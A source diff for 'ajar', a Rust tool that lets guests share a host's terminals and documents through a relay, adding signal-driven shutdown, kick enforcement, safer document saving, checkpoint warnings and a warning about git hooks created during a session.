@@ -1,7 +1,8 @@
 //! ajar — leave a machine open to someone.
 //!
-//! v0: shared terminals over a link. No sandbox, no editing, no persistence.
-//! See the build spec for what that deliberately leaves out and why.
+//! The folder, the terminals, the open documents and the session's key, and
+//! what each guest may do with them: docs/dev/agent.md, and security.md for
+//! what is enforced and what is only said.
 
 mod archive;
 mod checkpoint;
@@ -11,6 +12,8 @@ mod fileops;
 mod guard;
 mod ids;
 mod limits;
+mod outbound;
+mod passes;
 mod pty;
 mod sandbox;
 mod secrets;
@@ -35,10 +38,11 @@ use tracing::{debug, warn};
 
 use crate::client::{RelayEvent, RelayHandle};
 use crate::docs::Docs;
+use crate::outbound::Outbound;
 use crate::pty::{PtyExit, PtyOutput, PtyRegistry};
 use crate::ui::{Action, GuestRow, KickStep, Status, Ui};
 use crate::usage::Sampler;
-use crate::workspace::{FsEvent, Workspace, MAX_ENTRIES};
+use crate::workspace::{FsEvent, NotEditable, Workspace, MAX_ENTRIES};
 
 /// A sustained install trips the resync threshold over and over. A full
 /// tree is not cheap, so rebuild at most this often.
@@ -154,13 +158,11 @@ struct Host {
     resync_pending: bool,
     out_tx: mpsc::UnboundedSender<PtyOutput>,
     exit_tx: mpsc::UnboundedSender<PtyExit>,
-    outbound: mpsc::UnboundedSender<Frame>,
+    outbound: Outbound,
     lock_state: std::sync::Arc<std::sync::atomic::AtomicBool>,
-    /// Shared with the relay connection: every guest let in, by the hash of
-    /// their page's secret, less anyone kicked.
-    admitted: client::Admitted,
-    /// Which of those secrets each guest here introduced themselves with.
-    passes: HashMap<u32, String>,
+    /// Every guest let in, by the hash of their page's secret, less anyone
+    /// kicked.
+    passes: passes::Passes,
     /// Names of guests who have gone, for the terminals they left running.
     departed: HashMap<u32, String>,
     /// Downloads on their way out, by guest and id.
@@ -229,6 +231,69 @@ impl Host {
             .sample(&self.ptys.roots(), std::mem::take(&mut self.pty_busy));
         self.state.terminals = ui::terminal_rows(&self.ptys.ids(), &openers, &sampled);
     }
+
+    /// Draw the panel. A terminal that cannot be drawn on is one that is gone
+    /// or going, which arrives as a signal, and is no reason to leave without
+    /// saving anything.
+    fn draw(&mut self) {
+        if let Err(e) = self.ui.draw(&self.state) {
+            debug!("could not draw the panel: {e:#}");
+        }
+    }
+}
+
+/// Whether the relay ends the connection within `wait`, which is how it
+/// answers a close.
+async fn hung_up(events: &mut mpsc::UnboundedReceiver<RelayEvent>, wait: Duration) -> bool {
+    tokio::time::timeout(wait, async {
+        while let Some(event) = events.recv().await {
+            if matches!(event, RelayEvent::Disconnected(_)) {
+                break;
+            }
+        }
+    })
+    .await
+    .is_ok()
+}
+
+/// Whether whoever started the agent asked for a hangup to be ignored, as
+/// `nohup` does. Listening for one is taking that back. Found out by asking a
+/// shell to listen for one, which is something a shell may not take back.
+#[cfg(unix)]
+fn hangup_is_ignored() -> bool {
+    std::process::Command::new("/bin/sh")
+        .args(["-c", "trap 'exit 3' HUP; kill -HUP $$; exit 0"])
+        .status()
+        .is_ok_and(|s| s.code() == Some(0))
+}
+
+/// How long closing may take. What it waits for is a disk, a terminal, the
+/// relay and other people's programs, and each has been seen to stop.
+const WAY_OUT: Duration = Duration::from_secs(8);
+
+/// Set once there is nothing left to lose by being ended.
+static OUT: std::sync::atomic::AtomicBool = std::sync::atomic::AtomicBool::new(false);
+
+/// Leave, whatever is still in the way, if closing has not come to an end in
+/// [`WAY_OUT`]. Asked to stop and not stopping, the agent had to be killed,
+/// and left its terminal without a cursor or an echo.
+fn leave_in_time() {
+    static ONCE: std::sync::Once = std::sync::Once::new();
+    ONCE.call_once(|| {
+        std::thread::spawn(|| {
+            std::thread::sleep(WAY_OUT);
+            if OUT.load(std::sync::atomic::Ordering::SeqCst) {
+                return;
+            }
+            // On a thread of its own: the terminal may be what is stuck.
+            std::thread::spawn(|| {
+                ui::hand_back();
+                eprintln!("ajar: closing took too long, so it was left half done");
+            });
+            std::thread::sleep(Duration::from_millis(300));
+            std::process::exit(1);
+        });
+    });
 }
 
 fn main() -> Result<()> {
@@ -262,6 +327,12 @@ fn main() -> Result<()> {
                 .is_some_and(|p| std::os::unix::net::UnixStream::connect(p).is_ok());
             std::process::exit(if reached { 0 } else { 1 });
         }
+        if let Err(e) = secrets::leave_behind() {
+            eprintln!(
+                "ajar: the credentials in this shell's environment could not be left out of \
+                 ajar's own ({e}), where a guest may be able to read them"
+            );
+        }
     }
     run()
 }
@@ -286,15 +357,28 @@ async fn run() -> Result<()> {
     // without telling the relay, stranding the session for its whole grace
     // period. A signal stream queues from the moment it is created.
     let (interrupt_tx, mut interrupt) = mpsc::unbounded_channel::<()>();
+    // Not only ctrl-c: a machine shutting down, a service stopped and a
+    // window closed say it with other signals, which until 23 December ended
+    // the agent where it stood — the last edits unsaved, the terminal in the
+    // panel's screen with no cursor, and guests waiting for a host who was not
+    // coming back.
     #[cfg(unix)]
     {
         use tokio::signal::unix::SignalKind;
-        let mut signal = tokio::signal::unix::signal(SignalKind::interrupt())
-            .context("installing the interrupt handler")?;
-        tokio::spawn(async move {
-            let _ = signal.recv().await;
-            let _ = interrupt_tx.send(());
-        });
+        let mut kinds = vec![SignalKind::interrupt(), SignalKind::terminate()];
+        if !hangup_is_ignored() {
+            kinds.push(SignalKind::hangup());
+        }
+        for kind in kinds {
+            let mut signal = tokio::signal::unix::signal(kind)
+                .context("installing the handlers for being asked to stop")?;
+            let interrupt_tx = interrupt_tx.clone();
+            tokio::spawn(async move {
+                let _ = signal.recv().await;
+                let _ = interrupt_tx.send(());
+                leave_in_time();
+            });
+        }
     }
     #[cfg(not(unix))]
     tokio::spawn(async move {
@@ -319,7 +403,8 @@ async fn run() -> Result<()> {
         sandbox::Sandbox::build(&verdict.path, !args.no_network)
     };
     let caps = limits::Limits::new(args.max_terminals, args.max_processes);
-    let mark = checkpoint::create(&verdict.path);
+    let was_in_git = guard::in_a_repository(&verdict.path);
+    let marked = checkpoint::create(&verdict.path, &|path| sandbox.may_be_written(path));
     let found = secrets::scan(&verdict.path, &workspace.filter());
     let withheld = secrets::withheld_env();
 
@@ -376,7 +461,8 @@ async fn run() -> Result<()> {
             names.push_str(&format!(", and {} more", withheld.len() - SHOWN));
         }
         warnings.push(format!(
-            "withheld from guests' shells, because they look like credentials: {names}"
+            "withheld from guests' shells, because they look like credentials or lead to your \
+             other programs: {names}"
         ));
     }
     if !caps.enforces_processes() {
@@ -402,16 +488,35 @@ async fn run() -> Result<()> {
             },
         ));
     }
-    match &mark {
-        Some(c) if c.had_changes => warnings.push(format!(
-            "checkpoint saved, including uncommitted work — undo everything with: {}",
+    let mark = match marked {
+        Ok(mark) => mark,
+        // It used to be said of a folder with no repository, and of this,
+        // which looks to the host like having one, nothing at all.
+        Err(why) => {
+            warnings.push(format!(
+                "no checkpoint of this folder could be made, so there is nothing to go back to \
+                 if a guest changes something — {why}"
+            ));
+            None
+        }
+    };
+    if let Some(c) = &mark {
+        warnings.push(format!(
+            "checkpoint saved{} — to put its files back: {}",
+            if c.had_changes {
+                ", including uncommitted work"
+            } else {
+                ""
+            },
             c.restore_command()
-        )),
-        Some(c) => warnings.push(format!(
-            "checkpoint saved — undo everything with: {}",
-            c.restore_command()
-        )),
-        None => {}
+        ));
+        if !c.left_out.is_empty() {
+            warnings.push(format!(
+                "not in the checkpoint, as they could not be read or are repositories of \
+                 their own: {}",
+                named(&c.left_out)
+            ));
+        }
     }
     let mut state = ui::State::new(
         folder.clone(),
@@ -465,8 +570,7 @@ async fn run() -> Result<()> {
         exit_tx,
         outbound: relay.outbound.clone(),
         lock_state,
-        admitted,
-        passes: HashMap::new(),
+        passes: passes::Passes::new(admitted),
         departed: HashMap::new(),
         downloads: HashMap::new(),
         latest_download: HashMap::new(),
@@ -477,6 +581,7 @@ async fn run() -> Result<()> {
         worked_tx,
     };
 
+    let mut refused = None;
     let mut online = false;
     let mut warned_offline = false;
     // Whether the link has ever worked. Once it has, a failed reconnect is a
@@ -504,7 +609,7 @@ async fn run() -> Result<()> {
     let mut resync_tick = tokio::time::interval(Duration::from_millis(250));
     let mut sample_tick = tokio::time::interval(SAMPLE_INTERVAL);
     host.refresh_panel();
-    host.ui.draw(&host.state)?;
+    host.draw();
 
     loop {
         // When the next open document is to be written: woken for exactly
@@ -561,6 +666,13 @@ async fn run() -> Result<()> {
                         // Before anything is resent: who is actually here. Joins
                         // and leaves during the gap were announced to nobody.
                         reconcile(&participants, &mut host)?;
+                        // And whoever was put out while the relay could not
+                        // hear it: they were still in, with a shell, and the
+                        // panel said they had been kicked.
+                        let here: Vec<u32> = participants.iter().map(|p| p.id).collect();
+                        for id in host.passes.still_here(&here) {
+                            let _ = host.outbound.send(kick(id)?);
+                        }
                         if resumed {
                             host.log("reconnected — guests kept their session");
                             resend_after_gap(&mut host)?;
@@ -612,10 +724,20 @@ async fn run() -> Result<()> {
                         online = false;
                     }
                     RelayEvent::Refused(why) => {
-                        eprintln!("\n  relay refused the session: {why}\n");
-                        return Ok(());
+                        // Said below, once the panel is gone: said here, it
+                        // was drawn over, and the agent left as if it had
+                        // done what it was asked.
+                        refused = Some(why);
+                        break;
                     }
-                    RelayEvent::Frame(frame) => handle_frame(frame, &mut host)?,
+                    RelayEvent::Frame(frame) => {
+                        // One guest's request that failed is not the end of
+                        // everybody's session.
+                        if let Err(e) = handle_frame(frame, &mut host) {
+                            warn!("a guest's request failed: {e:#}");
+                            host.log(format!("something a guest asked for failed: {e:#}"));
+                        }
+                    }
                 }
             }
             built = built_rx.recv() => {
@@ -629,7 +751,7 @@ async fn run() -> Result<()> {
                 }
             }
             output = out_rx.recv() => {
-                let Some(PtyOutput { pty_id, mut bytes }) = output else { break };
+                let Some(PtyOutput { pty_id, mut bytes, mut counted }) = output else { break };
                 // A program printing fast is read eight kilobytes at a time,
                 // and each read was a frame: sealed, sent and drawn by
                 // itself. What is already waiting from the same terminal goes
@@ -637,7 +759,10 @@ async fn run() -> Result<()> {
                 let mut next = None;
                 while bytes.len() < PTY_FRAME {
                     match out_rx.try_recv() {
-                        Ok(more) if more.pty_id == pty_id => bytes.extend_from_slice(&more.bytes),
+                        Ok(more) if more.pty_id == pty_id => {
+                            bytes.extend_from_slice(&more.bytes);
+                            counted.with(more.counted);
+                        }
                         Ok(other) => {
                             next = Some(other);
                             break;
@@ -645,13 +770,15 @@ async fn run() -> Result<()> {
                         Err(_) => break,
                     }
                 }
-                for PtyOutput { pty_id, bytes } in [Some(PtyOutput { pty_id, bytes }), next].into_iter().flatten() {
+                let first = PtyOutput { pty_id, bytes, counted };
+                for PtyOutput { pty_id, bytes, counted } in [Some(first), next].into_iter().flatten() {
                     // Not what a shell says as it dies, after its terminal
                     // was closed and everyone told so: bytes for a terminal
                     // nobody has.
                     if host.ptys.get(pty_id).is_some() {
                         host.pty_busy = true;
-                        let _ = host.outbound.send(Frame::stream(Channel::Pty, pty_id, TARGET_ALL, bytes));
+                        let frame = Frame::stream(Channel::Pty, pty_id, TARGET_ALL, bytes);
+                        let _ = host.outbound.send_in_turn(frame, Some(counted));
                     }
                 }
             }
@@ -662,7 +789,7 @@ async fn run() -> Result<()> {
             }
             _ = sample_tick.tick() => {
                 host.refresh_panel();
-                host.ui.draw(&host.state)?;
+                host.draw();
             }
             action = actions.recv(), if keys_open => {
                 let Some(action) = action else {
@@ -671,27 +798,22 @@ async fn run() -> Result<()> {
                 };
                 match host.state.kick_step(&action) {
                     KickStep::Chosen(id) => {
-                        // Out for good, past a relay restart too.
-                        if let Some(hash) = host.passes.remove(&id) {
-                            if let Ok(mut set) = host.admitted.lock() {
-                                set.remove(&hash);
-                            }
-                        }
                         if let Some(name) = host.guests.get(&id).cloned() {
-                            let _ = host.outbound.send(Frame::json(
-                                Channel::Control,
-                                TARGET_ALL,
-                                &Control::Kick { participant_id: id },
-                            )?);
-                            host.log(format!("kicked {name}"));
+                            host.passes.kick(id);
+                            let _ = host.outbound.send(kick(id)?);
+                            host.log(if online {
+                                format!("kicked {name}")
+                            } else {
+                                format!("kicked {name} — they are out as soon as the relay is back")
+                            });
                         } else {
                             host.log(format!("nobody here is {id}"));
                         }
-                        host.ui.draw(&host.state)?;
+                        host.draw();
                         continue;
                     }
                     KickStep::Pending => {
-                        host.ui.draw(&host.state)?;
+                        host.draw();
                         continue;
                     }
                     KickStep::Ignored => {}
@@ -699,7 +821,7 @@ async fn run() -> Result<()> {
                 match action {
                     Action::Quit => {
                         host.state.status = Status::Closing;
-                        host.ui.draw(&host.state)?;
+                        host.draw();
                         break;
                     }
                     // Only ever meaningful inside "kick which one?".
@@ -770,7 +892,7 @@ async fn run() -> Result<()> {
                     }
                     Action::Redraw => {}
                 }
-                host.ui.draw(&host.state)?;
+                host.draw();
             }
             fs_event = fs_events.recv() => {
                 let Some(fs_event) = fs_event else { break };
@@ -781,11 +903,11 @@ async fn run() -> Result<()> {
                 // A terminal a guest closed is gone from the list already and
                 // was said to be closed then; the shell kept ready was never
                 // anyone's. Only one that ended by itself is news.
-                if host.ptys.exited(pty_id) {
+                if let Some(exit_code) = host.ptys.exited(pty_id) {
                     let _ = host.outbound.send(Frame::json(
                         Channel::Pty,
                         TARGET_ALL,
-                        &Pty::Closed { pty_id, exit_code: 0 },
+                        &Pty::Closed { pty_id, exit_code },
                     )?);
                     host.log(format!("terminal {pty_id} closed"));
                 }
@@ -798,21 +920,42 @@ async fn run() -> Result<()> {
         }
     }
 
+    leave_in_time();
     // The debounce timer will never tick again. Persist every CRDT change
     // before telling the relay and guests that the session is gone.
     flush_all_documents(&mut host);
 
     // Tell the relay this is deliberate, so it tears the session down now
-    // instead of holding it open for a reconnect that is not coming.
-    let _ = host
-        .outbound
-        .send(Frame::json(Channel::Control, TARGET_ALL, &Control::Close)?);
+    // instead of holding it open for a reconnect that is not coming. After the
+    // last edits, for whoever is reading them; and if those are not away in a
+    // moment, ahead of them, since a session nobody was told is over keeps its
+    // guests waiting for the whole of the relay's grace.
+    let close = Frame::json(Channel::Control, TARGET_ALL, &Control::Close)?;
+    let _ = host.outbound.send_in_turn(close.clone(), None);
     shutdown.trigger();
-    tokio::time::sleep(Duration::from_millis(120)).await;
+    if online && !hung_up(&mut events, Duration::from_millis(120)).await {
+        let _ = host.outbound.send(close);
+        hung_up(&mut events, Duration::from_secs(3)).await;
+    }
+    // "Every terminal ends" is what the host was told.
+    host.ptys.end_all();
 
     host.ui.restore();
-    println!("\n  closed {} — the link no longer works.", host.state.link);
-    farewell(&verdict.path, mark.as_ref());
+    OUT.store(true, std::sync::atomic::Ordering::SeqCst);
+    if let Some(why) = refused {
+        bail!("the relay refused the session: {}", ui::printable(&why));
+    }
+    ui::say(&format!(
+        "\n  closed {} — the link no longer works.",
+        host.state.link
+    ));
+    if let Some(warning) = made_here(&verdict.path, was_in_git) {
+        ui::say(warning);
+    }
+    let parting = farewell(mark.as_ref());
+    if !parting.is_empty() {
+        ui::say(parting.trim_end_matches('\n'));
+    }
     Ok(())
 }
 
@@ -838,6 +981,11 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
             return Ok(());
         }
     }
+    // What a guest sends is stamped with their number, which the relay checks.
+    // From one put out it is dropped, until the relay has let them go.
+    if frame.channel != Channel::Control && host.passes.is_kicked(frame.target) {
+        return Ok(());
+    }
     match frame.channel {
         Channel::Control => match frame.parse_json::<Control>()? {
             Control::Joined { participant } => on_join(&participant, host)?,
@@ -855,6 +1003,7 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
         Channel::Pty if frame.stream_id == STREAM_CONTROL => match frame.parse_json::<Pty>()? {
             Pty::Open { cols, rows } => {
                 let asker = frame.target;
+                let (cols, rows) = pty::fitting(cols, rows).unwrap_or((80, 24));
                 // A shell nobody here may type into is a process for nothing.
                 let allowed = if host.state.read_only {
                     Err("the host has made this session read-only".to_string())
@@ -872,10 +1021,27 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
                     host.log(format!("refused a terminal — {reason}"));
                     return Ok(());
                 }
-                host.sizes.insert(asker, (cols, rows));
-                let (id, printed) =
+                // A machine out of processes or open files cannot start one,
+                // and that is this guest's terminal, not the session: it ended
+                // the agent, and with it every terminal everyone had.
+                let opened =
                     host.ptys
-                        .open(cols, rows, asker, host.out_tx.clone(), host.exit_tx.clone())?;
+                        .open(cols, rows, asker, host.out_tx.clone(), host.exit_tx.clone());
+                let (id, printed) = match opened {
+                    Ok(opened) => opened,
+                    Err(e) => {
+                        host.outbound.send(Frame::json(
+                            Channel::Pty,
+                            asker,
+                            &Pty::Refused {
+                                reason: "the host's machine could not start one".into(),
+                            },
+                        )?)?;
+                        host.log(format!("could not start a terminal: {e:#}"));
+                        return Ok(());
+                    }
+                };
+                host.sizes.insert(asker, (cols, rows));
                 host.outbound.send(Frame::json(
                     Channel::Pty,
                     TARGET_ALL,
@@ -900,9 +1066,13 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
                     .unwrap_or_else(|| "someone".into());
                 host.log(format!("{who} opened terminal {id}"));
             }
+            // Also from somebody who may only watch: what they watch is as
+            // small as their window.
             Pty::Resize { cols, rows, .. } => {
-                host.sizes.insert(frame.target, (cols, rows));
-                reflow(host);
+                if let Some(size) = pty::fitting(cols, rows) {
+                    host.sizes.insert(frame.target, size);
+                    reflow(host);
+                }
             }
             Pty::Close { pty_id } => {
                 // Read-only is watching: it stops a guest's keys, and so it
@@ -912,19 +1082,21 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
                 if host.state.read_only {
                     return Ok(());
                 }
+                if !host.ptys.remove(pty_id) {
+                    return Ok(());
+                }
                 let who = host
                     .guests
                     .get(&frame.target)
                     .cloned()
                     .unwrap_or_else(|| "someone".into());
                 host.log(format!("{who} closed terminal {pty_id}"));
-                host.ptys.remove(pty_id);
                 host.outbound.send(Frame::json(
                     Channel::Pty,
                     TARGET_ALL,
                     &Pty::Closed {
                         pty_id,
-                        exit_code: 0,
+                        exit_code: pty::HUNG_UP,
                     },
                 )?)?;
             }
@@ -993,9 +1165,10 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
         Channel::Doc if frame.stream_id == STREAM_CONTROL => match frame.parse_json::<DocMsg>()? {
             DocMsg::Open { path } => on_doc_open(&path, frame.target, host)?,
             DocMsg::Close { doc_id } => {
-                if let Some((path, contents)) = host.docs.close(doc_id, frame.target) {
-                    write_last(&path, &contents, host);
-                }
+                let reader = frame.target;
+                close_documents(host, |docs| {
+                    docs.close(doc_id, reader).into_iter().collect()
+                });
             }
             other => debug!("ignoring doc message: {other:?}"),
         },
@@ -1094,17 +1267,7 @@ fn handle_frame(frame: Frame, host: &mut Host) -> Result<()> {
                 // Vouched for to a restarted relay, so that a locked session
                 // does not shut this guest out when they come back to it.
                 if let Some(resume) = resume.filter(|r| r.len() <= 128) {
-                    use sha2::{Digest, Sha256};
-                    let hash: String = Sha256::digest(resume.as_bytes())
-                        .iter()
-                        .map(|b| format!("{b:02x}"))
-                        .collect();
-                    if let Ok(mut set) = host.admitted.lock() {
-                        if set.len() < 1024 {
-                            set.insert(hash.clone());
-                        }
-                    }
-                    host.passes.insert(frame.target, hash);
+                    host.passes.introduced(frame.target, &resume);
                 }
                 // A guest re-introduces itself whenever the host comes back,
                 // because an introduction made during the gap went nowhere.
@@ -1144,7 +1307,7 @@ fn on_doc_open(path: &str, reader: u32, host: &mut Host) -> Result<()> {
     // fine, and this one have changed since.
     let contents = match host.workspace.editable(path) {
         Ok(text) => text,
-        Err(why) => return refuse(host, &why),
+        Err(why) => return refuse(host, &why.to_string()),
     };
 
     let (doc_id, state) = host.docs.open(path, &contents, reader);
@@ -1308,17 +1471,36 @@ fn write_back(path: &str, contents: &str, host: &mut Host) -> Result<(), Unsaved
     // An open document may have changed underneath us since it was admitted.
     // Never replace a now-binary or over-limit file with the stale editable
     // prefix the CRDT was originally seeded from.
-    host.workspace
-        .editable(path)
-        .map_err(Unsaved::NotEditable)?;
-    let filter = host.workspace.filter();
-    // `resolve` rather than `resolve_unchecked`: it canonicalises, so a
-    // symlink planted where the document used to be cannot redirect the write
-    // out of the workspace.
-    let abs = filter
-        .resolve(path)
-        .ok_or_else(|| Unsaved::NotEditable("deleted or moved".into()))?;
-    atomic_write(&abs, filter.root(), contents.as_bytes()).map_err(Unsaved::Failed)
+    if on_disk(path, host)? == contents {
+        return Ok(());
+    }
+    fileops::save(&host.workspace.filter(), path, contents.as_bytes()).map_err(Unsaved::Failed)
+}
+
+/// What an open document's file has in it, if that can still be edited.
+fn on_disk(path: &str, host: &Host) -> Result<String, Unsaved> {
+    host.workspace.editable(path).map_err(|why| match why {
+        NotEditable::Never(why) => Unsaved::NotEditable(why),
+        NotEditable::JustNow(e) => Unsaved::Failed(e),
+    })
+}
+
+/// Close documents for whoever is letting go of them, everything saved first
+/// as any save is. What `closing` gives back and could not be saved is tried
+/// once more, and what was not changed is not written: until 23 December the
+/// last one to close a file wrote what they had been reading back over it,
+/// whatever had been done to it on disk since.
+fn close_documents(
+    host: &mut Host,
+    closing: impl FnOnce(&mut docs::Docs) -> Vec<(String, String)>,
+) {
+    flush_all_documents(host);
+    let unsaved = host.docs.pending_writes();
+    for (path, contents) in closing(&mut host.docs) {
+        if unsaved.iter().any(|(_, p, _)| *p == path) {
+            write_last(&path, &contents, host);
+        }
+    }
 }
 
 /// Write a document nobody has open any more, saying so if that fails.
@@ -1333,94 +1515,6 @@ fn write_last(path: &str, contents: &str, host: &mut Host) {
             host.log(format!("could not write {path}: {e}"));
         }
     }
-}
-
-/// Replace the directory entry rather than opening it for writing. If a
-/// sandboxed process swaps the file for a symlink, persistence replaces that
-/// symlink itself and never follows it to an outside target.
-fn atomic_write(
-    path: &std::path::Path,
-    workspace: &std::path::Path,
-    contents: &[u8],
-) -> std::io::Result<()> {
-    use std::fs::OpenOptions;
-    use std::io::Write;
-    use std::sync::atomic::{AtomicU64, Ordering};
-
-    static NEXT_TEMP: AtomicU64 = AtomicU64::new(0);
-
-    let trusted_root = workspace.canonicalize()?;
-    let parent = path
-        .parent()
-        .ok_or_else(|| std::io::Error::other("document has no parent directory"))?
-        .canonicalize()?;
-    if !parent.starts_with(&trusted_root) {
-        return Err(std::io::Error::new(
-            std::io::ErrorKind::PermissionDenied,
-            "document parent escaped the workspace",
-        ));
-    }
-    let file_name = path
-        .file_name()
-        .ok_or_else(|| std::io::Error::other("document has no file name"))?;
-    let destination = parent.join(file_name);
-    let permissions = std::fs::metadata(path)?.permissions();
-    for _ in 0..100 {
-        let n = NEXT_TEMP.fetch_add(1, Ordering::Relaxed);
-        let temp = parent.join(format!(".ajar-write-{}-{n}", std::process::id()));
-        let mut file = match OpenOptions::new().write(true).create_new(true).open(&temp) {
-            Ok(file) => file,
-            Err(e) if e.kind() == std::io::ErrorKind::AlreadyExists => continue,
-            Err(e) => return Err(e),
-        };
-        if !temp
-            .canonicalize()
-            .is_ok_and(|real| real.starts_with(&trusted_root))
-        {
-            drop(file);
-            let _ = std::fs::remove_file(&temp);
-            return Err(std::io::Error::new(
-                std::io::ErrorKind::PermissionDenied,
-                "temporary document escaped the workspace",
-            ));
-        }
-        let written = file
-            .write_all(contents)
-            .and_then(|()| file.sync_all())
-            .and_then(|()| file.set_permissions(permissions.clone()));
-        drop(file);
-        if let Err(e) = written {
-            let _ = std::fs::remove_file(&temp);
-            return Err(e);
-        }
-        if !matches!(parent.canonicalize(), Ok(ref real) if real == &parent) {
-            let _ = std::fs::remove_file(&temp);
-            return Err(std::io::Error::new(
-                std::io::ErrorKind::PermissionDenied,
-                "document parent changed during write-back",
-            ));
-        }
-        // Unix rename atomically replaces the entry. Windows requires
-        // removing it first; remove_file deletes a symlink itself.
-        #[cfg(windows)]
-        match std::fs::remove_file(&destination) {
-            Ok(()) => {}
-            Err(e) if e.kind() == std::io::ErrorKind::NotFound => {}
-            Err(e) => {
-                let _ = std::fs::remove_file(&temp);
-                return Err(e);
-            }
-        }
-        let result = std::fs::rename(&temp, &destination);
-        if result.is_err() {
-            let _ = std::fs::remove_file(&temp);
-        }
-        return result;
-    }
-    Err(std::io::Error::new(
-        std::io::ErrorKind::AlreadyExists,
-        "could not allocate a temporary document path",
-    ))
 }
 
 /// Fold changes that happened on disk into any document that is open on them.
@@ -1439,20 +1533,32 @@ fn reconcile_docs(paths: &[String], host: &mut Host) {
             // with the reason. It used to stay open and editable, and every
             // keystroke went nowhere while the log said so four times a
             // second.
-            Err(why) => {
+            Err(NotEditable::Never(why)) => {
                 close_doc(doc_id, &why, host);
                 continue;
             }
+            // Could not be read this time, for a reason that is not the
+            // file's. The write looks at it again before it writes over it.
+            Err(NotEditable::JustNow(e)) => {
+                host.log(format!("{path} changed on disk and could not be read: {e}"));
+                continue;
+            }
         };
-        if let Some(update) = host.docs.reconcile(doc_id, &text) {
-            let _ = host.outbound.send(Frame::stream(
-                Channel::Doc,
-                doc_id,
-                TARGET_ALL,
-                DocKind::Update.frame(&update),
-            ));
-            host.log(format!("{path} changed on disk"));
-        }
+        fold_in(doc_id, path, &text, host);
+    }
+}
+
+/// Merge what a document's file now holds into it, for everyone, when that is
+/// not what was last written there.
+fn fold_in(doc_id: u32, path: &str, text: &str, host: &mut Host) {
+    if let Some(update) = host.docs.reconcile(doc_id, text) {
+        let _ = host.outbound.send(Frame::stream(
+            Channel::Doc,
+            doc_id,
+            TARGET_ALL,
+            DocKind::Update.frame(&update),
+        ));
+        host.log(format!("{path} changed on disk"));
     }
 }
 
@@ -1472,7 +1578,16 @@ fn flush_all_documents(host: &mut Host) {
 /// Write one open document, and close it if its file is no longer there to
 /// write to. A failure that may pass — a full disk — is retried next tick,
 /// and said once rather than on every one of them.
+///
+/// What is on disk is merged in first. The watcher says when a file changes,
+/// but a moment later, and in a burst it says only that much did: a document
+/// saved in between was written over a file it had never seen.
 fn save(id: u32, path: &str, contents: &str, host: &mut Host) {
+    if let Ok(text) = on_disk(path, host) {
+        fold_in(id, path, &text, host);
+    }
+    let merged = host.docs.get(id).map(|doc| doc.contents());
+    let contents = merged.as_deref().unwrap_or(contents);
     match write_back(path, contents, host) {
         Ok(()) => {
             host.docs.mark_written(id, contents);
@@ -1519,15 +1634,12 @@ fn forget(participant_id: u32, host: &mut Host) {
     if who != "…" && who != "someone" {
         host.departed.insert(participant_id, who.clone());
     }
-    // Their secret stays vouched for: leaving looks exactly like a blip.
-    host.passes.remove(&participant_id);
+    host.passes.left(participant_id);
     host.downloads.retain(|(to, _), _| *to != participant_id);
     host.latest_download.remove(&participant_id);
     host.uploads.retain(|(from, _), _| *from != participant_id);
     host.latest_find.remove(&participant_id);
-    for (path, contents) in host.docs.drop_reader(participant_id) {
-        write_last(&path, &contents, host);
-    }
+    close_documents(host, |docs| docs.drop_reader(participant_id));
     host.log(format!("{who} left"));
 }
 
@@ -1599,6 +1711,7 @@ fn resend_after_gap(host: &mut Host) -> Result<()> {
 /// Someone connected. The relay does not know their name, so at this point
 /// neither do we — it arrives separately, encrypted, as `Presence::Iam`.
 fn on_join(participant: &Participant, host: &mut Host) -> Result<()> {
+    host.passes.arrived(participant.id);
     host.joined_at.insert(participant.id, Instant::now());
     host.guests
         .entry(participant.id)
@@ -1612,6 +1725,15 @@ fn on_join(participant: &Participant, host: &mut Host) -> Result<()> {
     send_read_only(participant.id, host)?;
     broadcast_roster(host)?;
     Ok(())
+}
+
+/// The relay told to put somebody out.
+fn kick(participant_id: u32) -> Result<Frame, ajar_proto::FrameError> {
+    Frame::json(
+        Channel::Control,
+        TARGET_ALL,
+        &Control::Kick { participant_id },
+    )
 }
 
 /// Tell someone whether the terminals take their typing.
@@ -1670,6 +1792,11 @@ fn flush_resync(host: &mut Host) {
             let tree = host.workspace.tree();
             send_fs(host, &tree);
             host.snapshot_due = Some(Instant::now());
+            // Which files moved was not kept, so any open one may have: a
+            // branch checked out left it showing the old text, and the next
+            // key typed wrote that back.
+            let open = host.docs.paths();
+            reconcile_docs(&open, host);
         }
         Err(e) => warn!("rescan failed: {e}"),
     }
@@ -1700,7 +1827,7 @@ fn open_workspace(path: &Path, force: bool) -> Result<(Workspace, usize)> {
 
 /// Send every live terminal, each followed by its ring buffer, so whoever
 /// receives this walks into a session already in progress.
-fn announce_ptys(target: u32, ptys: &PtyRegistry, outbound: &mpsc::UnboundedSender<Frame>) {
+fn announce_ptys(target: u32, ptys: &PtyRegistry, outbound: &Outbound) {
     for id in ptys.ids() {
         let Some(session) = ptys.get(id) else {
             continue;
@@ -1735,9 +1862,6 @@ fn reflow(host: &mut Host) {
     else {
         return;
     };
-    if cols == 0 || rows == 0 {
-        return;
-    }
     for id in host.ptys.ids() {
         let Some(session) = host.ptys.get_mut(id) else {
             continue;
@@ -1763,28 +1887,93 @@ fn reflow(host: &mut Host) {
     }
 }
 
+/// A repository in a folder that was in none is a guest's, and with nothing to
+/// compare it with there is no checkpoint to say so.
+fn made_here(root: &Path, was_in_git: bool) -> Option<&'static str> {
+    (!was_in_git && root.join(".git").symlink_metadata().is_ok()).then_some(
+        "  !  a git repository was made in this folder while it was open. Its config and\n     \
+         its hooks can name programs that git then runs, for you and for a prompt that\n     \
+         shows the branch: look at them, or delete .git, before you use git here.",
+    )
+}
+
 /// What changed while the door was open, and how to put it back.
-fn farewell(root: &Path, mark: Option<&checkpoint::Checkpoint>) {
-    let Some(mark) = mark else { return };
-    let changed = checkpoint::changed_since(root, mark);
-    if changed.is_empty() {
-        println!("  nothing in the folder changed.\n");
-        return;
-    }
-    let shown: Vec<&str> = changed.iter().take(5).map(|s| s.as_str()).collect();
-    println!(
-        "\n  {} file{} changed: {}{}",
-        changed.len(),
-        if changed.len() == 1 { "" } else { "s" },
-        shown.join(", "),
-        if changed.len() > 5 {
-            format!(", and {} more", changed.len() - 5)
